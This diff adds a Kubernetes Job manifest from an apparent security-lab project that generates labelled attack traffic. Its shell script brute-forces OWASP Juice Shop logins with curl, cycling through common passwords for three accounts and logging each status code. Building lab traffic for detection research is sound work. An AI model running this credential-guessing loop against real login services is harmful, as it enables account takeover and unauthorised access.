@@ -1,0 +1,77 @@
+# Run E (e1): login brute force as a curl loop (P5 run protocol, docs/runbook-runs.md).
+# Copied from runs/s1/tools-check.yaml: same security context, image, timeout wrapper.
+# hydra's http-post-form fights with Juice Shop's JSON body, so the loop is curl (runbook,
+# step 1b). Source label stays "hydra": the plan's name for this run, and cmd/featurize
+# labels it an attack. Wrong passwords return 401, a right one 200; the pre-test pod
+# confirmed 401 on 2026-12-17. One "status NNN" line per attempt, which the capture counts.
+apiVersion: batch/v1
+kind: Job
+metadata:
+  name: login-e1
+  labels:
+    run: e1
+    source: hydra
+  annotations:
+    argocd.argoproj.io/sync-wave: "1"
+spec:
+  backoffLimit: 0
+  activeDeadlineSeconds: 900
+  template:
+    metadata:
+      labels:
+        run: e1
+        source: hydra
+        role: traffic-source
+    spec:
+      restartPolicy: Never
+      automountServiceAccountToken: false
+      enableServiceLinks: false
+      securityContext:
+        runAsNonRoot: true
+        runAsUser: 10001               # the image's tools user
+        runAsGroup: 10001
+        seccompProfile:
+          type: RuntimeDefault
+      containers:
+        - name: login
+          image: ghcr.io/ivanwe2/underattack-attack-tools:2afdc781b21d206e99aa2c21848c9af2eab67a50@sha256:de3fa26f4edf25f6d88d5e22f1f0dfc572aee22a3c4096c86458e1c08e014b0a
+          env:
+            - name: TARGET
+              value: http://traefik-lab.kube-system.svc.cluster.local:8100
+          command: [sh, -c]
+          args:
+            - |
+              H="Host: juice-shop.homelab.internal"
+              users="admin@juice-sh.op jim@juice-sh.op bender@juice-sh.op"
+              timeout 840 sh -c '
+                head -n 50 /lists/xato-net-10-million-passwords-1000.txt | while read -r pw; do
+                  for u in '"$users"'; do
+                    code=$(curl -s -o /dev/null -w "%{http_code}" -H "'"$H"'" \
+                      -H "Content-Type: application/json" \
+                      --data "{\"email\":\"$u\",\"password\":\"$pw\"}" \
+                      "$TARGET/rest/user/login")
+                    echo "status $code"
+                    sleep 1
+                  done
+                done'
+              s=$?
+              [ "$s" -eq 124 ] && s=0   # stopped at the run length: a normal end
+              exit "$s"
+          securityContext:
+            allowPrivilegeEscalation: false
+            readOnlyRootFilesystem: true
+            capabilities:
+              drop: [ALL]
+          volumeMounts:
+            - name: tmp
+              mountPath: /tmp
+          resources:
+            requests:
+              cpu: 50m
+              memory: 64Mi
+            limits:
+              memory: 256Mi
+      volumes:
+        - name: tmp
+          emptyDir:
+            sizeLimit: 64Mi
